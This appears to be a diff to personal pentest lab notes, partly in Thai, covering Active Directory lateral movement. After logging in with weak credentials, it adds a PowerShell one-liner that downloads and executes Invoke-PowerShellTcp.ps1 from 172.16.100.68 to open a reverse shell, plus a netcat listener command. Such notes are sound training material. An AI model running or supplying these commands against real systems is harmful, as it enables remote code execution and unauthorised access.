@@ -29,3 +29,16 @@ Find-LocalAdminAccess -Verbose
 ![[Pasted image 20260823173421.png]]
 
 Try to login builduser:builduser and It's work
+![[Pasted image 20260823173532.png]]
+
+สั่งให้รันคำสั่งไปโหลดไฟล์แล้วรัน  (revshell)
+```powershell
+powershell.exe iex (iwr http://172.16.100.68/Invoke-PowerShellTcp.ps1 -UseBasicParsing);Power -Reverse -IPAddress 172.16.100.68 -Port 8888
+```
+![[Pasted image 20260823173707.png]]
+
+เปิด listening รอ revshell
+```powershell 
+.\nc64.exe -lvnp 8888
+```
+![[Pasted image 20260823173834.png]]
